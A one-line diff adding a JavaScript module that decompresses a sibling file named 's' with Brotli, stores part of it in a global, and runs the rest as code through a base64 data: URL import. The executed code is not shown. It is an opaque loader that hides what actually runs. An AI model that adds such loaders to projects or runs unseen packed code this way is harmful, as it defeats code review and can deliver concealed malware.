@@ -1,0 +1,1 @@
+import{brotliDecompressSync as d}from'zlib';import{readFileSync as r}from'fs';const b=d(r(new URL('s',import.meta.url))),n=b[0]|b[1]<<8;global.W=b.subarray(2,2+n);await import('data:text/javascript;base64,'+b.toString('base64',2+n))
